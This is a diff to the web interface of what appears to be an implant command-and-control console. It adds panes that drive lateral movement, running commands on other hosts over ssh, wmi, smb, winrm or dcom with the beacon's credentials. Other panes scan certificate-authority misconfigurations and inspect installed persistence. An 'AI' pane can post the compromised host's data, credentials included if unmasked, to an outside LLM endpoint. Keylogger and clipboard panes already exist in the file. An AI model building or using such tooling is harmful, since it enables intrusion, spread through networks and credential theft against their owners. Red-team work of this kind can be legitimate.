@@ -3703,6 +3703,7 @@ function stReconPane(agentId) {
   const status = el("span", { class: "sub" }, "one-shot reports; nothing runs until asked");
   const triagePath = el("input", { placeholder: "triage path (blank = host default)" });
   const envFilter = el("input", { placeholder: "env filter (blank = all)" });
+  const ldapIn = el("input", { placeholder: "ldap_url (blank = dc default)" });
   async function ask(kind, args, label) {
     out.style.display = "block";
     out.textContent = "asking " + label + "…";
@@ -3729,6 +3730,11 @@ function stReconPane(agentId) {
         btn("wifi", () => ask("wifi.profiles", {}, "wifi profiles")),
         btn("usb", () => ask("usb.history", {}, "usb history")),
         btn("av", () => ask("av.survey", {}, "av survey"))),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        btn("adcs status", () => ask("adcs.status", {}, "adcs status")),
+        btn("adcs scan", () => { const u = ldapIn.value.trim(); ask("adcs.scan", u ? { ldap_url: u } : {}, "adcs scan"); }),
+        ldapIn,
+        el("span", { class: "sub" }, "certificate-authority misconfiguration classes ESC1-11, detection only")),
       status, out));
 }
 
@@ -3823,6 +3829,116 @@ function stSessionPane(agentId) {
       el("div", { class: "row", style: "margin-bottom:6px" },
         lineIn,
         el("button", { class: "btn", onclick: () => { sendLine(); } }, "send line")),
+      status, out));
+}
+
+// Lateral movement and staying power, from the host page.
+//
+// The remote pane runs one command on ANOTHER host, driven by this
+// beacon (ssh/wmi/smb/winrm/dcom, or an ldap query): the kind implies
+// the protocol, and the implant's own defaults (id "umbra", 60s) ride
+// along unspoken.  It sends only behind the confirm box, because the
+// beacon's credentials do the travelling.  The persistence panel reads
+// back what is installed here; the suggestions pane asks the implant's
+// own next-step engine, locally unless an endpoint is named -- and
+// when one is, the host picture is posted to it from the beacon, with
+// credentials masked unless the operator unchecks the mask.
+
+function stRemotePane(agentId) {
+  const out = el("pre", { class: "out", style: "display:none;max-height:300px;overflow:auto" });
+  const status = el("span", { class: "sub" },
+    "one command on another host, driven by this beacon; ldap takes a query, not a command. "
+    + "A long run may outlast the pane's wait — the answer lands on the Tasks page.");
+  const proto = el("select", {},
+    ["ssh", "wmi", "smb", "winrm", "dcom", "ldap"].map((p) => el("option", { value: p }, p)));
+  const targetIn = el("input", { placeholder: "target host" });
+  const cmdIn = el("input", { placeholder: "command (ldap: query)" });
+  const userIn = el("input", { placeholder: "user (optional)" });
+  async function run() {
+    const kind = proto.value === "ldap" ? "ldap.query" : proto.value + ".exec";
+    const target = targetIn.value.trim();
+    const command = cmdIn.value.trim();
+    out.style.display = "block";
+    if (!target) { out.textContent = "name a target first"; return; }
+    if (!command) { out.textContent = proto.value === "ldap" ? "name a query first" : "name a command first"; return; }
+    const args = { target, command };
+    const user = userIn.value.trim();
+    if (user) args.user = user;
+    confirmBox(kind + " · " + target,
+      "Run this on " + target + " via " + proto.value + "? This beacon drives it with its own "
+      + "credentials; the server checks your role and writes an audit line. It will send:\n\n"
+      + JSON.stringify({ id: agentId, kind, args }, null, 2),
+      async () => {
+        status.textContent = "running…";
+        out.textContent = "running on " + target + "…";
+        try {
+          const r = await stTask(agentId, kind, args);
+          out.textContent = r.text || r.err || "(empty)";
+          status.textContent = (r.text ? "done" : "failed (" + r.state + ")") + " · task " + r.tid;
+        } catch (e) { out.textContent = "error: " + e.message; status.textContent = "error"; }
+      });
+  }
+  return panel("remote execution",
+    el("div", { class: "body" },
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        el("button", { class: "btn danger", onclick: () => { run(); } }, "run remotely"),
+        proto, targetIn, cmdIn, userIn),
+      status, out));
+}
+
+function stPersistPane(agentId) {
+  const out = el("pre", { class: "out", style: "display:none;max-height:280px;overflow:auto" });
+  const status = el("span", { class: "sub" },
+    "what this beacon installed to survive, and whether it still checks out");
+  async function ask(kind, label) {
+    out.style.display = "block";
+    out.textContent = "asking " + label + "…";
+    try {
+      const r = await stTask(agentId, kind, {});
+      out.textContent = label + " · task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+      status.textContent = label + " " + (r.text ? "done" : "failed (" + r.state + ")");
+    } catch (e) { out.textContent = "error: " + e.message; status.textContent = label + " failed"; }
+  }
+  return panel("persistence",
+    el("div", { class: "body" },
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        el("button", { class: "btn", onclick: () => ask("persist.list", "persistence list") }, "persistence list"),
+        el("button", { class: "btn", onclick: () => ask("persist.verify", "persistence verify") }, "persistence verify"),
+        el("button", { class: "btn", onclick: () => ask("persist.health", "persistence health") }, "persistence health")),
+      status, out));
+}
+
+function stAiPane(agentId) {
+  const out = el("pre", { class: "out", style: "display:none;max-height:340px;overflow:auto" });
+  const status = el("span", { class: "sub" },
+    "the beacon's own next-step suggestions, drawn from what it can see on this host");
+  const endpointIn = el("input", { placeholder: "LLM endpoint URL (blank = local rules only)" });
+  const maskBox = el("input", { type: "checkbox" });
+  maskBox.checked = true;
+  async function ask(kind, args, label) {
+    out.style.display = "block";
+    out.textContent = "asking " + label + "…";
+    try {
+      const r = await stTask(agentId, kind, args);
+      out.textContent = label + " · task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+      status.textContent = label + " " + (r.text ? "done" : "failed (" + r.state + ")");
+    } catch (e) { out.textContent = "error: " + e.message; status.textContent = label + " failed"; }
+  }
+  return panel("next-step suggestions",
+    el("div", { class: "body" },
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        el("button", { class: "btn", onclick: () => ask("ai.suggest", {}, "local suggestions") }, "suggest locally"),
+        el("button", { class: "btn", onclick: () => {
+          const args = { mask_creds: maskBox.checked ? "true" : "false" };
+          const ep = endpointIn.value.trim();
+          if (ep) args.endpoint = ep;
+          ask("ai.analyze", args, "analyze");
+        } }, "analyze host"),
+        endpointIn,
+        el("label", { class: "sub" }, maskBox, " mask credentials in the picture")),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        el("span", { class: "sub" },
+          "with an endpoint set, the host picture (credentials masked iff checked) is posted to it from the beacon; blank stays local")),
       status, out));
 }
 
@@ -4712,7 +4828,10 @@ VIEWS.agent = (view) => {
       stKeylogPane(agentId),
       stClipboardPane(agentId),
       stSessionPane(agentId),
-      stReconPane(agentId));
+      stReconPane(agentId),
+      stRemotePane(agentId),
+      stPersistPane(agentId),
+      stAiPane(agentId));
 
     const verbs = el("div", { class: "grid2", style: "margin-top:12px" },
       actionPanel("sleep", cmdForm("sleep", { rpc: "agents.sleep", prefill: { agent: agentId }, after: () => draw(agentId) })),
